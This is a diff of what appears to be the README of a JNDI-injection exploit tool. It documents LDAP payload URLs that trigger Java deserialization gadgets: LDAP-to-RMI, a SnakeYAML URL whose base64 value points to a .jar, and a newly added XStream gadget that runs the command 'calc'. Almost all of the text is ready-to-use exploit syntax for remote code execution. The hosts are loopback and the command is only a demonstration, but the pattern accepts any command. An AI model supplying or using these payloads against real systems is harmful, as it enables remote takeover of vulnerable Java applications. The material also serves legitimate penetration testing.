@@ -74,3 +74,11 @@ ldap://127.0.0.1:1389/ldap2rmi/rmi参数
 ```
 ldap://127.0.0.1:1389/snakeyaml/url/base64/aHR0cDovLzEyNy4wLjAuMS8xLmphcg==
 ```
+
+# XStream
+
+依赖：com.thoughtworks.xstream.XStream
+
+```
+ldap://127.0.0.1:1389/xstream/command/calc
+```
